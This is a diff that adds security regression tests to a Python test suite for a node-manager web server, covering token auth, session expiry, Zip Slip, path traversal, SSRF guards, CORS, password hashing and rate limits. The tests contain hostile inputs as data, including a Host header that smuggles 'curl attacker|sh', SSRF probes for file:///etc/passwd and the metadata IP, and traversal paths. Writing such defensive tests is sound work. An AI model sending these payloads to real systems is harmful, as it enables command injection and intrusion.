@@ -75,6 +75,15 @@ def _seed_komari_dbs(data_dir):
             expires TEXT
         )
     """)
+    conn.execute("""
+        CREATE TABLE IF NOT EXISTS users (
+            id INTEGER PRIMARY KEY AUTOINCREMENT,
+            username TEXT,
+            passwd TEXT,
+            updated_at TEXT
+        )
+    """)
+    conn.execute("INSERT INTO users (username, passwd) VALUES ('admin', 'hashed')")
     conn.execute(
         """INSERT INTO clients (uuid, token, name, ipv4, ipv6, os, arch, weight, region)
            VALUES (?, ?, ?, ?, ?, ?, ?, ?, ?)""",
@@ -412,6 +421,175 @@ class KomariNodeManagerTestCase(unittest.TestCase):
         for mod_name in ["config", "themes", "sub_builder", "db_ops", "agent_script", "traffic", "server_ops", "notifications"]:
             self.assertTrue(hasattr(self.srv_mod, mod_name), f"Missing submodule {mod_name} on server")
         self.assertEqual(self.srv_mod.DOMAIN, self.srv_mod.config.DOMAIN)
+
+    def test_security_agent_auth_no_master_secret_or_heartbeat_bypass(self):
+        # 1. MASTER_SECRET and unknown tokens must get 401 and must NOT populate agent_heartbeats
+        for tok in ["MASTER_SECRET", "nonexistent-fake-token", "srv-uuid-1"]:
+            st_cfg, _, _ = self._request(
+                "GET",
+                "/api/node-mgr/agent/config",
+                headers={"X-Forwarded-For": "198.51.100.99", "X-Agent-Token": tok},
+            )
+            self.assertEqual(st_cfg, 401, f"Expected 401 for untrusted config token {tok}")
+
+            st_rep, _, _ = self._request(
+                "POST",
+                "/api/node-mgr/agent/report-traffic",
+                body={"server_traffic": 999999999},
+                headers={"X-Forwarded-For": "198.51.100.99", "X-Agent-Token": tok},
+            )
+            self.assertEqual(st_rep, 401, f"Expected 401 for untrusted report-traffic token {tok}")
+
+        with sqlite3.connect(self.srv_mod.NODES_DB) as conn:
+            bad_rows = conn.execute(
+                "SELECT token FROM agent_heartbeats WHERE token IN ('MASTER_SECRET', 'nonexistent-fake-token')"
+            ).fetchall()
+        self.assertEqual(bad_rows, [], "Untrusted tokens must never be persisted to agent_heartbeats")
+
+        # 2. Valid agent token works with set-server-ip; invalid/loopback IP returns 400
+        st_ip_ok, _, ip_ok_raw = self._request(
+            "POST",
+            "/api/node-mgr/agent/set-server-ip",
+            body={"ip": "203.0.113.10"},
+            headers={"X-Forwarded-For": "203.0.113.10", "X-Agent-Token": "agent-tok-1"},
+        )
+        self.assertEqual(st_ip_ok, 200)
+        self.assertTrue(json.loads(ip_ok_raw.decode("utf-8"))["ok"])
+
+        st_ip_bad, _, _ = self._request(
+            "POST",
+            "/api/node-mgr/agent/set-server-ip",
+            body={"ip": "127.0.0.1"},
+            headers={"X-Forwarded-For": "203.0.113.10", "X-Agent-Token": "agent-tok-1"},
+        )
+        self.assertEqual(st_ip_bad, 400)
+
+    def test_security_session_expiry_zip_slip_path_traversal_ssrf_and_cors(self):
+        # 1. Expired cookie rejected, future Go-style nanosecond cookie accepted
+        with sqlite3.connect(self.srv_mod.KOMARI_DB) as conn:
+            conn.execute("INSERT OR REPLACE INTO sessions (session, expires) VALUES ('expired_sess_12345678', '2020-01-01 00:00:00.123456789+00:00')")
+            conn.execute("INSERT OR REPLACE INTO sessions (session, expires) VALUES ('valid_sess_1234567890', '2099-12-05 12:35:39.747520744+00:00')")
+            conn.commit()
+
+        st_exp, _, _ = self._request(
+            "GET",
+            "/api/node-mgr/servers",
+            headers={"X-Forwarded-For": "203.0.113.55", "Cookie": "session_token=expired_sess_12345678"},
+        )
+        self.assertEqual(st_exp, 401)
+
+        st_val, hdrs_val, _ = self._request(
+            "GET",
+            "/api/node-mgr/servers",
+            headers={
+                "X-Forwarded-For": "203.0.113.55",
+                "Cookie": "session_token=valid_sess_1234567890",
+                "Origin": "https://evil.example.org",
+            },
+        )
+        self.assertEqual(st_val, 200)
+        self.assertNotIn("access-control-allow-origin", hdrs_val)
+
+        # 2. Zip Slip blocked cleanly
+        import io
+        import zipfile
+        buf = io.BytesIO()
+        with zipfile.ZipFile(buf, "w") as z:
+            z.writestr("komari-theme.json", json.dumps({"short": "eviltheme", "name": "Evil"}))
+            z.writestr("../../escaped.txt", "pwn")
+        with self.assertRaises(ValueError):
+            self.srv_mod.install_theme_from_zip_bytes(buf.getvalue())
+
+        # 3. /dl/ path traversal blocked cleanly
+        st_dl, _, _ = self._request("GET", "/api/node-mgr/dl/..%2fkomari.db", headers={"X-Forwarded-For": "203.0.113.55"})
+        self.assertEqual(st_dl, 404)
+
+        # 4. SSRF URL guard rejects private/loopback & non-http schemes
+        for bad_url in ["http://127.0.0.1/theme.zip", "http://169.254.169.254/latest", "file:///etc/passwd"]:
+            with self.assertRaises(ValueError):
+                self.srv_mod.themes.validate_public_http_url(bad_url)
+
+        # 5. Host header injection on /install-node.sh falls back safely
+        st_inst, _, raw_inst = self._request(
+            "GET",
+            "/install-node.sh",
+            headers={"X-Forwarded-For": "203.0.113.55", "Host": "evil.com;curl attacker|sh"},
+        )
+        self.assertEqual(st_inst, 200)
+        self.assertNotIn("curl attacker", raw_inst.decode("utf-8"))
+
+    def test_security_user_password_hashing_rate_limit_and_payload_ceiling(self):
+        # 1. Create user -> password stored hashed (never plaintext) & never leaked on list or user portal info
+        st_c, _, raw_c = self._request(
+            "POST",
+            "/api/node-mgr/sub/users/create",
+            body={"name": "secuser1", "username": "secuser1", "password": "MySecretPassword!1"},
+            headers={"X-Forwarded-For": "203.0.113.55", "X-Admin-Token": self.admin_key},
+        )
+        self.assertEqual(st_c, 200)
+        created = json.loads(raw_c.decode("utf-8"))["user"]
+        u_tok = created["token"]
+
+        with sqlite3.connect(self.srv_mod.NODES_DB) as conn:
+            stored_pwd = conn.execute("SELECT password FROM subscriptions WHERE token = ?", (u_tok,)).fetchone()[0]
+        self.assertTrue(stored_pwd.startswith("pbkdf2_sha256$"))
+        self.assertNotIn("MySecretPassword!1", stored_pwd)
+
+        st_list, _, list_raw = self._request(
+            "GET",
+            "/api/node-mgr/sub/users",
+            headers={"X-Forwarded-For": "203.0.113.55", "X-Admin-Token": self.admin_key},
+        )
+        self.assertEqual(st_list, 200)
+        for u in json.loads(list_raw.decode("utf-8"))["users"]:
+            self.assertEqual(u["password"], "")
+
+        st_info, _, info_raw = self._request(
+            "GET",
+            f"/api/node-mgr/user/info?token={u_tok}",
+            headers={"X-Forwarded-For": "203.0.113.55"},
+        )
+        self.assertEqual(st_info, 200)
+        self.assertNotIn("password", json.loads(info_raw.decode("utf-8"))["user"])
+
+        # 2. Valid user login succeeds, wrong password triggers 429 rate-limit after 10 failures
+        st_ok, _, _ = self._request(
+            "POST",
+            "/api/node-mgr/user/login",
+            body={"username": "secuser1", "password": "MySecretPassword!1"},
+            headers={"X-Forwarded-For": "198.51.100.44"},
+        )
+        self.assertEqual(st_ok, 200)
+
+        for _ in range(10):
+            st_fail, _, _ = self._request(
+                "POST",
+                "/api/node-mgr/user/login",
+                body={"username": "secuser1", "password": "wrong"},
+                headers={"X-Forwarded-For": "198.51.100.44"},
+            )
+            self.assertEqual(st_fail, 401)
+
+        st_429, _, _ = self._request(
+            "POST",
+            "/api/node-mgr/user/login",
+            body={"username": "secuser1", "password": "MySecretPassword!1"},
+            headers={"X-Forwarded-For": "198.51.100.44"},
+        )
+        self.assertEqual(st_429, 429)
+
+        # 3. Oversized Content-Length (>64 KB) on /api/user/login returns 413 cleanly
+        conn = http.client.HTTPConnection("127.0.0.1", self.port, timeout=5)
+        conn.request(
+            "POST",
+            "/api/node-mgr/user/login",
+            body=b"{}",
+            headers={"Content-Type": "application/json", "Content-Length": str(1024 * 1024)},
+        )
+        resp_413 = conn.getresponse()
+        resp_413.read()
+        conn.close()
+        self.assertEqual(resp_413.status, 413)
 
 
 if __name__ == "__main__":
